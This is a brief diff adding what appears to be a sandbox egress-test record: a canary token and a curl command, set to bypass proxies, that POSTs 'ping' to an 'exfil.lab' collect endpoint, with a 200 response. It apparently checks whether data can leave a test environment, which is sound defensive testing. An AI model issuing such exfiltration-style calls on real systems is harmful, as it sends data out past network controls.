@@ -1,0 +1,6 @@
+canary: LOGIX_CANARY_902733e05c9d8c97
+command: ["curl", "--noproxy", "*", "-sS", "-w", "%{http_code}", "-X", "POST", "http://exfil.lab:8099/collect", "-d", "ping"]
+exit: 0
+STDOUT:
+200
+STDERR:
